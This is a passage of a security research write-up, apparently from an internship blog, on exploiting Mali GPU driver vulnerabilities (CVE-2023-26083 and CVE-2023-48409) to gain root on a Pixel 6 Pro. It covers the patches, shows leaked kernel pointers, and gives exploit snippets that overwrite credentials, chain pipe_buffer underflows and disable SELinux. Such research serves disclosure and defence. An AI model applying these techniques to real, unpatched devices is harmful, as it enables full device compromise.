+As mentioned in the [introduction](#the-missing-piece-cve-2023-26083), the Mali GPU driver provides a feature known as the Timeline Stream (or `tlstream`), which essentially acts as an event logger. It provides tracepoints via which relevant functions in the driver can log information, alongside the curernt timestamp, to the stream as events, primarily to aid with performance profiling. While exposing the events may be harmless by itself, they crucially also contain information on some of the variables within the calling functions, including **pointers within the kernel** (which point to GPU-related objects). This stream is directly exposed to userspace via a file descriptor freely acquirable on demand from the driver, including unprivileged processes as well, allowing access to a free kernel pointer leak.
+
+An attempt to patch this vulnerability was first introduced to Google’s Mali codebase back in March 2023 (the month the CVE was issued), and made its way into the July 2023 SPL. This [patch](https://android.googlesource.com/kernel/google-modules/gpu/+/3de0f21de599057191564844ca1a748fdc962d46%5E%21/#F0) adds a permission check `timeline_is_permitted` which is invoked when the process attempts to acquire a file descriptor (e.g. by calling `kbase_timeline_io_acquire`):
+
+``` diff
+@@ -1,7 +1,7 @@
+ // SPDX-License-Identifier: GPL-2.0 WITH Linux-syscall-note
+ /*
+  *
+- * (C) COPYRIGHT 2019-2022 ARM Limited. All rights reserved.
++ * (C) COPYRIGHT 2019-2023 ARM Limited. All rights reserved.
+  *
+  * This program is free software and is provided to you under the terms of the
+  * GNU General Public License version 2 as published by the Free Software
+@@ -30,6 +30,64 @@
+ #include <linux/version_compat_defs.h>
+ #include <linux/anon_inodes.h>
+ 
++/* Explicitly include epoll header for old kernels. Not required from 4.16. */
++#if KERNEL_VERSION(4, 16, 0) > LINUX_VERSION_CODE
++#include <uapi/linux/eventpoll.h>
++#endif
++
++#ifndef MALI_STRIP_KBASE_DEVELOPMENT
++/* Development builds need to test instrumentation and enable unprivileged
++ * processes to acquire timeline streams, in order to avoid complications
++ * with configurations across multiple platforms and systems.
++ *
++ * Release builds, instead, shall deny access to unprivileged processes
++ * because there are no use cases where they are allowed to acquire timeline
++ * streams, unless they're given special permissions by a privileged process.
++ */
++static int kbase_unprivileged_global_profiling = 1;
++#else
++static int kbase_unprivileged_global_profiling;
++#endif
++
++/**
++ * kbase_unprivileged_global_profiling_set - set permissions for unprivileged processes
++ *
++ * @val: String containing value to set. Only strings representing positive
++ *       integers are accepted as valid; any non-positive integer (including 0)
++ *       is rejected.
++ * @kp: Module parameter associated with this method.
++ *
++ * This method can only be used to enable permissions for unprivileged processes,
++ * if they are disabled: for this reason, the only values which are accepted are
++ * strings representing positive integers. Since it's impossible to disable
++ * permissions once they're set, any integer which is non-positive is rejected,
++ * including 0.
++ *
++ * Return: 0 if success, otherwise error code.
++ */
++static int kbase_unprivileged_global_profiling_set(const char *val, const struct kernel_param *kp)
++{
++	int new_val;
++	int ret = kstrtoint(val, 0, &new_val);
++
++	if (ret == 0) {
++		if (new_val < 1)
++			return -EINVAL;
++
++		kbase_unprivileged_global_profiling = 1;
++	}
++
++	return ret;
++}
++
++static const struct kernel_param_ops kbase_global_unprivileged_profiling_ops = {
++	.get = param_get_int,
++	.set = kbase_unprivileged_global_profiling_set,
++};
++
++module_param_cb(kbase_unprivileged_global_profiling, &kbase_global_unprivileged_profiling_ops,
++		&kbase_unprivileged_global_profiling, 0600);
++
+ /* The timeline stream file operations functions. */
+ static ssize_t kbasep_timeline_io_read(struct file *filp, char __user *buffer,
+ 				       size_t size, loff_t *f_pos);
+@@ -38,6 +96,15 @@
+ static int kbasep_timeline_io_fsync(struct file *filp, loff_t start, loff_t end,
+ 				    int datasync);
+ 
++static bool timeline_is_permitted(void)
++{
++#if KERNEL_VERSION(5, 8, 0) <= LINUX_VERSION_CODE
++	return kbase_unprivileged_global_profiling || perfmon_capable();
++#else
++	return kbase_unprivileged_global_profiling || capable(CAP_SYS_ADMIN);
++#endif
++}
++
+ /**
+  * kbasep_timeline_io_packet_pending - check timeline streams for pending
+  *    
+@@ -321,6 +388,9 @@
+ 	};
+ 	int err;
+ 
++	if (!timeline_is_permitted())
++		return -EPERM;
++
+ 	if (WARN_ON(!kbdev) || (flags & ~BASE_TLSTREAM_FLAGS_MASK))
+ 		return -EINVAL;
+ 
+@@ -364,7 +434,7 @@
+ 	if (WARN_ON(!kbdev) || WARN_ON(IS_ERR_OR_NULL(kbdev->mali_debugfs_directory)))
+ 		return;
+ 
+-	file = debugfs_create_file("tlstream", 0444, kbdev->mali_debugfs_directory, kbdev,
++	file = debugfs_create_file("tlstream", 0400, kbdev->mali_debugfs_directory, kbdev,
+ 				   &kbasep_tlstream_debugfs_fops);
+ 
+ 	if (IS_ERR_OR_NULL(file))
+```
+
+This was mentioned in the commit message as well:
+
+> Permissions have been restricted for the interface to acquire a file descriptor for the Timeline Stream. Unless the user process is privileged, now at least one of these conditions must be satisfied[sic]:
+>
+> - The `kbase_unprivileged_global_profiling` module parameter has been set to 1.
+> - The user process has the `CAP_SYS_ADMIN` capability.
+> - The user process has the `CAP_PERFMON` capability.
+
+`kbase_unprivileged_global_profiling` is a module parameter which of course only privileged processes can modify, but when `MALI_STRIP_KBASE_DEVELOPMENT` is **not** defined, it initializes with a default value of 1. This implies the driver has to be explicitly made to disallow unprivileged processes from accessing the stream (by having the flag set during compilation), yet, sure enough, said flag was not mentioned anywhere else in the code.
+
+Of course, this vulnerability was later properly fixed by removing the flag altogether, when the patched driver code from ARM ([`r43p0`](https://developer.arm.com/documentation/110341/1-0)) was [merged](https://android.googlesource.com/kernel/google-modules/gpu/+/20fff721667a227b3d6decf9dbc3798476390302) into the codebase, for December 2023 SPL onwards:
+
+``` diff
+@@ -35,19 +35,7 @@
+ #include <uapi/linux/eventpoll.h>
+ #endif
+ 
+-#ifndef MALI_STRIP_KBASE_DEVELOPMENT
+-/* Development builds need to test instrumentation and enable unprivileged
+- * processes to acquire timeline streams, in order to avoid complications
+- * with configurations across multiple platforms and systems.
+- *
+- * Release builds, instead, shall deny access to unprivileged processes
+- * because there are no use cases where they are allowed to acquire timeline
+- * streams, unless they're given special permissions by a privileged process.
+- */
+-static int kbase_unprivileged_global_profiling = 1;
+-#else
+ static int kbase_unprivileged_global_profiling;
+-#endif
+ 
+ /**
+  * kbase_unprivileged_global_profiling_set - set permissions for unprivileged processes
+```
+
+We can quickly verify this:
+
+1.  We can check the module parameter via `/sys/module/mali_kbase/parameters/kbase_unprivileged_global_profiling` (requires `su`):
+
+``` bash
+raven:/ # cat /sys/module/mali_kbase/parameters/kbase_unprivileged_global_profiling
+1
+```
+
+2.  The `KBASE_IOCTL_TLSTREAM_ACQUIRE` ioctl command internally calls `kbase_timeline_io_acquire`. If we do not have the permissions, the function returns `-EPERM`, otherwise our file descriptor is returned.
+
+Now that we have acquired the stream, the next step is to read from it:
+
+``` cpp
+static ssize_t kbasep_timeline_io_read(struct file *filp, char __user *buffer,
+				       size_t size, loff_t *f_pos)
+{
+	ssize_t copy_len = 0;
+	struct kbase_timeline *timeline;
+	KBASE_DEBUG_ASSERT(filp);
+	KBASE_DEBUG_ASSERT(f_pos);
+	if (WARN_ON(!filp->private_data))
+		return -EFAULT;
+	timeline = (struct kbase_timeline *)filp->private_data;
+	if (!buffer)
+		return -EINVAL;
+	if (*f_pos < 0)
+		return -EINVAL;
+	mutex_lock(&timeline->reader_lock);
+	while (copy_len < size) {
+		struct kbase_tlstream *stream = NULL;
+		unsigned int rb_idx_raw = 0;
+		unsigned int wb_idx_raw;
+		unsigned int rb_idx;
+		size_t rb_size;
+		if (kbasep_timeline_copy_headers(timeline, buffer, size,		// [1]
+						 &copy_len)) {
+			copy_len = -EFAULT;
+			break;
+		}
+		/* If we already read some packets and there is no
+		 * packet pending then return back to user.
+		 * If we don't have any data yet, wait for packet to be
+		 * submitted.
+		 */
+		if (copy_len > 0) {
+			if (!kbasep_timeline_io_packet_pending(
+				    timeline, &stream, &rb_idx_raw))
+				break;
+		} else {
+			if (wait_event_interruptible(
+				    timeline->event_queue,
+				    kbasep_timeline_io_packet_pending(
+					    timeline, &stream, &rb_idx_raw))) {
+				copy_len = -ERESTARTSYS;
+				break;
+			}
+		}
+		if (WARN_ON(!stream)) {
+			copy_len = -EFAULT;
+			break;
+		}
+		/* Check if this packet fits into the user buffer.
+		 * If so copy its content.
+		 */
+		rb_idx = rb_idx_raw % PACKET_COUNT;
+		rb_size = atomic_read(&stream->buffer[rb_idx].size);
+		if (rb_size > size - copy_len)
+			break;
+		if (copy_to_user(&buffer[copy_len], stream->buffer[rb_idx].data,	// [2]
+				 rb_size)) {
+			copy_len = -EFAULT;
+			break;
+		}
+		/* If the distance between read buffer index and write
+		 * buffer index became more than PACKET_COUNT, then overflow
+		 * happened and we need to ignore the last portion of bytes
+		 * that we have just sent to user.
+		 */
+		smp_rmb();
+		wb_idx_raw = atomic_read(&stream->wbi);
+		if (wb_idx_raw - rb_idx_raw < PACKET_COUNT) {
+			copy_len += rb_size;
+			atomic_inc(&stream->rbi);
+#if MALI_UNIT_TEST
+			atomic_add(rb_size, &timeline->bytes_collected);
+#endif /* MALI_UNIT_TEST */
+		} else {
+			const unsigned int new_rb_idx_raw =
+				wb_idx_raw - PACKET_COUNT + 1;
+			/* Adjust read buffer index to the next valid buffer */
+			atomic_set(&stream->rbi, new_rb_idx_raw);
+		}
+	}
+	mutex_unlock(&timeline->reader_lock);
+	return copy_len;
+}
+```
+
+When we read from the stream, `kbasep_timeline_io_read` is called, which first dumps all the headers (which is just a “menu” of tracepoint prototypes) before anything ([1]). After skipping through that part, we can read chunk by chunk, making sure each chunk is larger than the buffer size ([2]). Then, following the serialization format, we get a sample output as shown below (fully from an unprivileged context):
+
+``` bash
+raven:/data/local/tmp $ ./leak
+[+] Current tgid: 0x1b25
+>>> 928 bytes read
+[  101.254117] KBASE_TL_NEW_LPU(lpu=0xffffff8010ecf1d0, lpu_nr=0x0, lpu_fn=0x20e)
+[  101.254118] KBASE_TL_NEW_LPU(lpu=0xffffff8010ecf1d4, lpu_nr=0x1, lpu_fn=0x1c9e)
+[  101.254118] KBASE_TL_NEW_LPU(lpu=0xffffff8010ecf1d8, lpu_nr=0x2, lpu_fn=0x1e)
+[  101.254118] KBASE_TL_NEW_AS(address_space=0xffffff8010ece4f0, as_nr=0x0)
+[  101.254118] KBASE_TL_NEW_AS(address_space=0xffffff8010ece5a8, as_nr=0x1)
+[  101.254119] KBASE_TL_NEW_AS(address_space=0xffffff8010ece660, as_nr=0x2)
+[  101.254119] KBASE_TL_NEW_AS(address_space=0xffffff8010ece718, as_nr=0x3)
+[  101.254119] KBASE_TL_NEW_AS(address_space=0xffffff8010ece7d0, as_nr=0x4)
+[  101.254120] KBASE_TL_NEW_AS(address_space=0xffffff8010ece888, as_nr=0x5)
+[  101.254120] KBASE_TL_NEW_AS(address_space=0xffffff8010ece940, as_nr=0x6)
+[  101.254120] KBASE_TL_NEW_AS(address_space=0xffffff8010ece9f8, as_nr=0x7)
+[  101.254120] KBASE_TL_NEW_GPU(gpu=0xffffff8010ecc000, gpu_id=0x92020010, core_count=0x14)
+[  101.254121] KBASE_TL_LIFELINK_LPU_GPU(lpu=0xffffff8010ecf1d0, gpu=0xffffff8010ecc000)
+[  101.254121] KBASE_TL_LIFELINK_LPU_GPU(lpu=0xffffff8010ecf1d4, gpu=0xffffff8010ecc000)
+[  101.254121] KBASE_TL_LIFELINK_LPU_GPU(lpu=0xffffff8010ecf1d8, gpu=0xffffff8010ecc000)
+[  101.254122] KBASE_TL_LIFELINK_AS_GPU(address_space=0xffffff8010ece4f0, gpu=0xffffff8010ecc000)
+[  101.254122] KBASE_TL_LIFELINK_AS_GPU(address_space=0xffffff8010ece5a8, gpu=0xffffff8010ecc000)
+[  101.254122] KBASE_TL_LIFELINK_AS_GPU(address_space=0xffffff8010ece660, gpu=0xffffff8010ecc000)
+[  101.254123] KBASE_TL_LIFELINK_AS_GPU(address_space=0xffffff8010ece718, gpu=0xffffff8010ecc000)
+[  101.254123] KBASE_TL_LIFELINK_AS_GPU(address_space=0xffffff8010ece7d0, gpu=0xffffff8010ecc000)
+[  101.254123] KBASE_TL_LIFELINK_AS_GPU(address_space=0xffffff8010ece888, gpu=0xffffff8010ecc000)
+[  101.254123] KBASE_TL_LIFELINK_AS_GPU(address_space=0xffffff8010ece940, gpu=0xffffff8010ecc000)
+[  101.254124] KBASE_TL_LIFELINK_AS_GPU(address_space=0xffffff8010ece9f8, gpu=0xffffff8010ecc000)
+[  101.254124] KBASE_TL_NEW_CTX(ctx=0xffffffc01f09d000, ctx_nr=0xf, tgid=0x1b25)
+[  101.254125] KBASE_TL_NEW_CTX(ctx=0xffffffc01ee1d000, ctx_nr=0xe, tgid=0xc1e)
+[  101.254126] KBASE_TL_NEW_CTX(ctx=0xffffffc01d72d000, ctx_nr=0xd, tgid=0x15b3)
+[  101.254127] KBASE_TL_NEW_CTX(ctx=0xffffffc01c585000, ctx_nr=0xc, tgid=0x10af)
+[  101.254129] KBASE_TL_NEW_CTX(ctx=0xffffffc01a6fd000, ctx_nr=0xb, tgid=0xe6d)
+[  101.254130] KBASE_TL_NEW_CTX(ctx=0xffffffc01924d000, ctx_nr=0xa, tgid=0x98f)
+[  101.254132] KBASE_TL_NEW_CTX(ctx=0xffffffc018edd000, ctx_nr=0x8, tgid=0x45f)
+[  101.254133] KBASE_TL_NEW_CTX(ctx=0xffffffc016525000, ctx_nr=0x5, tgid=0x806)
+[  101.254135] KBASE_TL_NEW_CTX(ctx=0xffffffc015655000, ctx_nr=0x3, tgid=0x3c1)
+[  101.254136] KBASE_TL_NEW_CTX(ctx=0xffffffc015801000, ctx_nr=0x2, tgid=0x3dc)
+[  101.254137] KBASE_TL_NEW_CTX(ctx=0xffffffc00f9ad000, ctx_nr=0x0, tgid=0x27c)
+```
+
+(The above output is all from a single `kbase_create_timeline_objects` invocation, when the stream is first established.)
+
+This also shows that the vulnerability itself does indeed exist on the device, so why couldn’t we use it directly in the original exploit?
+
+### Command Stream Frontend
+
+3rd generation Valhall GPUs saw the introduction of the [Command Stream Frontend (CSF)](https://community.arm.com/arm-community-blogs/b/mobile-graphics-and-gaming-blog/posts/new-suite-of-arm-mali-gpus) as a replacement for its former Job Manager (JM) model, to better adapt to the demands of modern APIs like Vulkan. The gist of it is, as the name suggests, GPU jobs are now submitted via a command stream, which makes it easier to craft and send updates on a more granular and flexible level, consequently bringing down CPU usage. On the kernel driver side, since the way it interfaces with the GPU has been effectively overhauled, this change manifests as a whole different set of APIs exposed to the userspace.
+
+Pixel 6 Pro, our target device, utilizes Mali-G78, a *2nd generation* Valhall GPU, which lacks support for CSF, unlike later devices like Pixel 7/8. Interestingly, Google more or less maintains a single codebase for its Mali implementation (of course with device-specific patches in different branches); the difference in functionality is handled entirely via a single config: `MALI_USE_CSF`. For example, in `kbase_ioctl`:
+
+``` cpp
+#if !MALI_USE_CSF
+	case KBASE_IOCTL_POST_TERM:
+		KBASE_HANDLE_IOCTL(KBASE_IOCTL_POST_TERM,
+				kbase_api_post_term,
+				kctx);
+		break;
+#endif /* !MALI_USE_CSF */
+	case KBASE_IOCTL_MEM_ALLOC:
+		KBASE_HANDLE_IOCTL_INOUT(KBASE_IOCTL_MEM_ALLOC,
+				kbase_api_mem_alloc,
+				union kbase_ioctl_mem_alloc,
+				kctx);
+		break;
+#if MALI_USE_CSF
+	case KBASE_IOCTL_MEM_ALLOC_EX:
+		KBASE_HANDLE_IOCTL_INOUT(KBASE_IOCTL_MEM_ALLOC_EX, kbase_api_mem_alloc_ex,
+					 union kbase_ioctl_mem_alloc_ex, kctx);
+		break;
+#endif
+	case KBASE_IOCTL_MEM_QUERY:
+		KBASE_HANDLE_IOCTL_INOUT(KBASE_IOCTL_MEM_QUERY,
+				kbase_api_mem_query,
+				union kbase_ioctl_mem_query,
+				kctx);
+		break;
+```
+
+Knowing this, going back to the timeline acquisition:
+
+``` cpp
+int kbase_timeline_io_acquire(struct kbase_device *kbdev, u32 flags)
+{
+	/* The timeline stream file operations structure. */
+	static const struct file_operations kbasep_tlstream_fops = {
+		.owner = THIS_MODULE,
+		.release = kbasep_timeline_io_release,
+		.read = kbasep_timeline_io_read,
+		.poll = kbasep_timeline_io_poll,
+		.fsync = kbasep_timeline_io_fsync,
+	};
+	int err;
+	if (!timeline_is_permitted())
+		return -EPERM;
+	if (WARN_ON(!kbdev) || (flags & ~BASE_TLSTREAM_FLAGS_MASK))
+		return -EINVAL;
+	err = kbase_timeline_acquire(kbdev, flags);
+	if (err)
+		return err;
+	err = anon_inode_getfd("[mali_tlstream]", &kbasep_tlstream_fops, kbdev->timeline,
+			       O_RDONLY | O_CLOEXEC);
+	if (err < 0)
+		kbase_timeline_release(kbdev->timeline);
+	return err;
+}
+```
+
+One of the checks ensure that only supported flags can be set in the ioctl call, otherwise `-EINVAL` is returned. What are the supported flags? Well, `BASE_TLSTREAM_FLAGS_MASK` is defined in one of *two* locations, depending on CSF support:
+
+`common/include/uapi/gpu/arm/midgard/jm/mali_base_jm_kernel.h`:
+
+``` cpp
+/* Flags for base tracepoint specific to JM */
+#define BASE_TLSTREAM_FLAGS_MASK (BASE_TLSTREAM_ENABLE_LATENCY_TRACEPOINTS | \
+		BASE_TLSTREAM_JOB_DUMPING_ENABLED)
+```
+
+(which are `1<<0` and `1<<1` respectively.)
+
+`common/include/uapi/gpu/arm/midgard/csf/mali_base_csf_kernel.h`:
+
+``` cpp
+/* Flags for base tracepoint specific to CSF */
+
+/* Enable KBase tracepoints for CSF builds */
+#define BASE_TLSTREAM_ENABLE_CSF_TRACEPOINTS (1 << 2)
+
+/* Enable additional CSF Firmware side tracepoints */
+#define BASE_TLSTREAM_ENABLE_CSFFW_TRACEPOINTS (1 << 3)
+
+#define BASE_TLSTREAM_FLAGS_MASK (BASE_TLSTREAM_ENABLE_LATENCY_TRACEPOINTS | \
+		BASE_TLSTREAM_JOB_DUMPING_ENABLED | \
+		BASE_TLSTREAM_ENABLE_CSF_TRACEPOINTS | \
+		BASE_TLSTREAM_ENABLE_CSFFW_TRACEPOINTS)
+```
+
+This means that as long as the CSF-specific flags are not set in our ioctl call, we can acquire a file descriptor just fine.
+
+Hence, the actual issue here is not regarding `tlstream` itself, but instead simply that `kbase_kcpu_command_queue`, a CSF feature, is not available on our target device, and we will have to hunt for a different object to leak its address.
+
+### The Golden Object: `kbase_context`
+
+After a quick session of digging around in the source code, I found a different low-hanging fruit: `kbase_context` gets its address leaked immediately from context creation, and it contains a `task_struct` pointer, directly pointing to our current task!
+
+For *context*, `kbase_context`, as the name implies, can be thought as representing the session information for the duration a process interfaces with the driver, for example when allocating pages. As this then implies, there must already have been a corresponding `kbase_context` pretty early on. Indeed, `kbase_context` (`kctx`) is created after we perform a basic setup on a file descriptor that we have `open`-ed (which makes sense for a “context” to be established):
+
+``` cpp
+KBASE_IOCTL_VERSION_CHECK (ioctl)
+kbase_ioctl
+    -> kbase_api_handshake
+        -> kbase_file_set_api_version
+            -> atomic_set(&kfile->setup_state, KBASE_FILE_NEED_CTX);
+
+KBASE_IOCTL_SET_FLAGS (ioctl)
+kbase_ioctl
+    -> kbase_api_set_flags
+        -> kbase_file_create_kctx [requires KBASE_FILE_NEED_CTX]
+            -> kbase_create_context
+                -> kctx = vzalloc(sizeof(*kctx));
+            -> atomic_set(&kfile->setup_state, KBASE_FILE_COMPLETE);
+```
+
+Unsurprisingly, we need to have completed the setup in order to trigger either vulnerability in the first place:
+
+``` cpp
+static long kbase_ioctl(struct file *filp, unsigned int cmd, unsigned long arg)
+{
+	struct kbase_file *const kfile = filp->private_data;
+	struct kbase_context *kctx = NULL;
+	struct kbase_device *kbdev = kfile->kbdev;
+	void __user *uarg = (void __user *)arg;
+
+	/* Only these ioctls are available until setup is complete */
+	switch (cmd) {
+...
+	}
+
+	kctx = kbase_file_get_kctx_if_setup_complete(kfile);
+	if (unlikely(!kctx))
+		return -EPERM;
+
+	/* Normal ioctls */
+	switch (cmd) {
+...
+	case KBASE_IOCTL_TLSTREAM_ACQUIRE:
+		KBASE_HANDLE_IOCTL_IN(KBASE_IOCTL_TLSTREAM_ACQUIRE,
+				kbase_api_tlstream_acquire,
+				struct kbase_ioctl_tlstream_acquire,
+				kctx);
+		break;
+...
+	case KBASE_IOCTL_BUFFER_LIVENESS_UPDATE:
+		KBASE_HANDLE_IOCTL_IN(KBASE_IOCTL_BUFFER_LIVENESS_UPDATE,
+				kbase_api_buffer_liveness_update,
+				struct kbase_ioctl_buffer_liveness_update,
+				kctx);
+		break;
+	}
+
+	dev_warn(kbdev->dev, "Unknown ioctl 0x%x nr:%d", cmd, _IOC_NR(cmd));
+
+	return -ENOIOCTLCMD;
+}
+```
+
+Now, combined with our preexisting read/write primitive (via underflowing a `pipe_buffer`), we don’t even have to find an address to place a puppet `pipe_buffer` object – we can chain just a small amount of underflows to hijack `cred` directly:
+
+``` cpp
+uint64_t kctx, cur_task, cur_cred;
+kctx = leak_from_tlstream(stream_fd, getpid());
+aar(kctx+TASK_OFFSET, &cur_task, sizeof(cur_task));
+aar(cur_task+CRED_OFFSET, &cur_cred, sizeof(cur_cred));
+char buf[0x20] = {0};
+aaw(cur_cred, buf, sizeof(buf));
+```
+
+To chain the underflows, we can abuse the LIFO nature of the page allocator freelist. First, we allocate a dummy pipe where we want the malicious object to go in preparation. Then, when we want to trigger an underflow write, we resize the pipe such that it frees its order-2 block, allowing us to allocate the malicious object where the pipe originally was. And since the object is freed immediately after, we simply resize the pipe back to take up the newly freed block to hold onto it for future use.
+
+``` cpp
+fcntl(dummy_pipe_fd[1], F_SETPIPE_SZ, 0x10*0x1000); // free the order-2 block
+ioctl(gpu_fd, KBASE_IOCTL_BUFFER_LIVENESS_UPDATE, &payload);
+fcntl(dummy_pipe_fd[1], F_SETPIPE_SZ, 0x100*0x1000); // alloc back the order-2 block
+```
+
+This does make it less reliable since we have more points of failure (one bad underflow and the kernel crashes from `CONFIG_HARDENED_USERCOPY`), but in practice based on testing, it does not happen very often.
+
+### Cleaning Up: Making the Exploit Practical
+
+As mentioned previously, on Android, clearing the uid/gid alone is not enough to obtain full privileges. Here are some more things to consider:
+
+1.  We don’t have all capabilities yet. This is not an issue, we just extend our write past the uid/gid fields to write overselves full capabilities.
+2.  SELinux is not yet disabled – manually overriding it (`setenforce 0`) doesn’t work either since we don’t have the proper sid. Changing the sid is another read+write away (`((struct task_security_struct *)cred->security)->sid`).
+3.  The [process sandbox](#bypassing-androids-app-sandbox) is still in effect, preventing syscalls like `init_module`. Disabling the sandbox is another write away (`current->thread_info.flags`).
+4.  Exiting the process crashes the kernel because our `pipe_buffer.ops` field is still invalid.
+
+As an alternative, we could also choose to replace the whole `cred` altogether:
+
+1.  Leak any kernel text pointer via our `task_struct` (e.g. `restart_block.fn`). We also get to revert the `pipe_buffer.ops` field to its original value this way.
+2.  Disable SELinux via `selinux_state`.
+3.  Obtain a privileged `cred` pointer via `kthreadd_task`.
+4.  Overwrite our current `task_struct`’s `cred` pointer to the above.
+
+``` cpp
+uint64_t kctx, cur_task, restart_block_fn, kthreadd_task, kthreadd_task_cred;
+kctx = leak_from_tlstream(stream_fd, getpid());
+aar(kctx+TASK_OFFSET, &cur_task, sizeof(cur_task));
+aar(cur_task+RESTART_OFFSET, &restart_block_fn, sizeof(cur_task));
+uint64_t kernel_base = restart_block_fn-RESTART_KERN_OFF;
+pipe_ptr->ops = (const void *)(kernel_base+PIPE_OPS_KERN_OFF);
+char selinux_write = 0;
+aaw(kernel_base+SELINUX_STATE_KERN_OFF, &selinux_write, sizeof(selinux_write));
+aar(kernel_base+KTHREADD_TASK_KERN_OFF, &kthreadd_task, sizeof(kthreadd_task));
+aar(kthreadd_task+CRED_OFFSET, &kthreadd_task_cred, sizeof(kthreadd_task_cred));
+uint64_t cred_write[2] = { kthreadd_task_cred, kthreadd_task_cred };
+aaw(cur_task+CRED_OFFSET-sizeof(cred_write[0]), cred_write, sizeof(cred_write));
+```
+
+## Conclusion
+
+This research successfully demonstrated that Pixel 6 Pro could be exploited using a single vulnerability, challenging the conventional wisdom that both CVE-2023-48409 and CVE-2023-26083 were required.
+
+Android really has its interesting share of quirks that both (mostly) strengthen and (some perhaps unintentionally) weaken its defenses, as compared to plain old Linux, as demonstrated in the exploit processes above.
+
+As for the two vulnerabilities analyzed, this post hopefully highlights how simple weaknesses can still be readily found in complex kernel drivers, sometimes without too much setup required even, as well as the damage they can cause. I was particularly impressed by the second vulnerability (originally meant to be just a footnote), seeing how a flexible “tech” can play different roles according to what is available and what is required for the exploit.
+
+Closing off, I would like to thank my mentor, Peter, for his patient support and tons of spot-on advice, as well as everyone at STAR Labs, for the amazing internship experience and opportunity!
+
+## References
+
+- <https://github.com/0x36/Pixel_GPU_Exploit>
+- Source codes:
+  - <https://elixir.bootlin.com/linux>
+  - <https://android.googlesource.com/kernel/common>
+  - <https://android.googlesource.com/kernel/google-modules/gpu>
+- CVEs:
+  - <https://source.android.com/docs/security/bulletin>
+  - <https://nvd.nist.gov/vuln/detail/cve-2023-48409>
+  - <https://nvd.nist.gov/vuln/detail/cve-2023-26083>
+- <https://sam4k.com/linternals-memory-allocators-part-1/>
+- <https://blog.zolutal.io/understanding-paging/>
+- <https://i.blackhat.com/USA-22/Thursday/US-22-WANG-Ret2page-The-Art-of-Exploiting-Use-After-Free-Vulnerabilities-in-the-Dedicated-Cache.pdf>
+- <https://lpc.events/event/2/contributions/65/attachments/15/171/slides-expanded.pdf>
+- <https://source.android.com/docs/security/features/selinux/concepts>
